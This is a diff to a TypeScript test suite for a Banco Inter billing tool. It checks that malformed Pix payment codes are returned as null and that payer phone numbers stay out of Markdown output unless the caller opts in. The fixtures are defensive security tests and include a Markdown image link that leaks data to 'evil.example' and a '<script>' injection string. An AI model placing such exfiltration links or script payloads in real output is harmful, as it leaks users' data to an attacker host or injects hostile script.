@@ -199,12 +199,14 @@ describe("inter_consultar_cobranca", () => {
     expect(md).not.toContain("123.456.789-09");
   });
 
-  it("Pix (M-02): payload com Markdown ou CRC inválido é recusado; válido sai como código", async () => {
+  it("Pix (M-02): payload com Markdown ou CRC inválido é descartado (null); válido sai como código", async () => {
     for (const bad of ["![x](https://evil.example/leak?q=) [link](https://evil)", `000201${"A".repeat(20)}63041234`, `${brCode()}\`x`]) {
       const fixture = item();
       fixture.pix.pixCopiaECola = bad;
       harness = await connect(() => json(200, fixture));
-      expect((await call("inter_consultar_cobranca", { codigo_solicitacao: CODIGO })).isError, bad).toBe(true);
+      const result = await call("inter_consultar_cobranca", { codigo_solicitacao: CODIGO, response_format: "json" });
+      expect(result.isError, bad).toBeFalsy();
+      expect(result.structuredContent, bad).toMatchObject({ pix: { copiaECola: null } });
       await harness.close();
       harness = undefined;
     }
@@ -212,12 +214,28 @@ describe("inter_consultar_cobranca", () => {
     expect(textOf(await call("inter_consultar_cobranca", { codigo_solicitacao: CODIGO }))).toContain(`\`${brCode()}\``);
   });
 
-  it("Pix copia e cola com caractere de controle é recusado (contrato)", async () => {
+  it("Pix copia e cola com caractere de controle vira null, sem derrubar a cobrança (N-02)", async () => {
     const bad = item();
     bad.pix.pixCopiaECola = "000201\n<script>";
     harness = await connect(() => json(200, bad));
-    const result = await call("inter_consultar_cobranca", { codigo_solicitacao: CODIGO });
-    expect(result.isError).toBe(true);
+    const result = await call("inter_consultar_cobranca", { codigo_solicitacao: CODIGO, response_format: "json" });
+    expect(result.isError).toBeFalsy();
+    expect(result.structuredContent).toMatchObject({ pix: { copiaECola: null } });
+  });
+
+  it("um Pix fora do padrão não derruba a lista inteira (N-02)", async () => {
+    const bad = item({ seuNumero: "2" });
+    bad.pix.pixCopiaECola = "";
+    harness = await connect(() => json(200, { totalPaginas: 1, ultimaPagina: true, cobrancas: [item(), bad] }));
+    const result = await call("inter_listar_cobrancas", { data_inicial: "2026-11-01", data_final: "2026-11-30", response_format: "json" });
+    expect(result.isError).toBeFalsy();
+    expect((result.structuredContent as { cobrancas: unknown[] }).cobrancas).toHaveLength(2);
+  });
+
+  it("telefone aparece no Markdown só com opt-in (N-04)", async () => {
+    harness = await connect(() => json(200, item({}, { ddd: "14", telefone: "999990000" })));
+    expect(textOf(await call("inter_consultar_cobranca", { codigo_solicitacao: CODIGO }))).not.toContain("999990000");
+    expect(textOf(await call("inter_consultar_cobranca", { codigo_solicitacao: CODIGO, incluir_dados_pagador: true }))).toContain("Telefone: 14 999990000");
   });
 });
 
